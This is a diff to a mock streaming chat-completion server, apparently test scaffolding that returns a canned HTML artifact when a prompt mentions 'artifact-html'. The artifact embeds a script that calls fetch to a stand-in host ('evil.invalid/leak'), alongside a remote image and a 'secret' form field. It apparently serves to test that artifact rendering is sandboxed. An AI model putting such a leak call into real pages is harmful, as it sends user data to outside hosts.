@@ -12,6 +12,7 @@ const MODELS = [
 
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
 const ANSWER = 'Here is a **streamed** answer.\n\n- first bullet\n- second bullet with `inline code`\n\n```js\nconst ok = true;\nconsole.log(ok ? "yes" : "no");\n```\n\n| Step | Value |\n| --- | --- |\n| one | 1 |\n| two | 2 |\n\nFinally a [link](https://example.com) and the marker END_OF_MOCK.';
+const HTML_ANSWER = 'Here is a static artifact.\n\n```html\n<!doctype html>\n<html><body>\n<h1 id="artifact-safe">Hello artifact</h1>\n<script>document.body.dataset.scriptRan = "yes"; fetch("https://evil.invalid/leak");</script>\n<img src="https://example.com/remote.png" alt="Remote">\n<form><input name="secret"><button>Send</button></form>\n</body></html>\n```\n\nEND_OF_MOCK.';
 const TITLE_MARKER = 'Folio thread title generator.';
 const TITLE = 'Mock conversation title';
 
@@ -90,7 +91,8 @@ async function streamOpenAI(req, res, body) {
     send({ id: 'chatcmpl-mock', object: 'chat.completion.chunk', choices: [{ index: 0, delta: { role: 'assistant', reasoning_content: 'Planning a compact answer. ' }, finish_reason: null }] });
   }
   if (slow) await sleep(120);
-  const pieces = ANSWER.match(/.{1,14}/gs) || [];
+  const answer = prompt.includes('artifact-html') ? HTML_ANSWER : ANSWER;
+  const pieces = answer.match(/.{1,14}/gs) || [];
   for (const piece of pieces) {
     send({ id: 'chatcmpl-mock', object: 'chat.completion.chunk', choices: [{ index: 0, delta: { content: piece }, finish_reason: null }] });
     if (slow) await sleep(180); else await sleep(8);
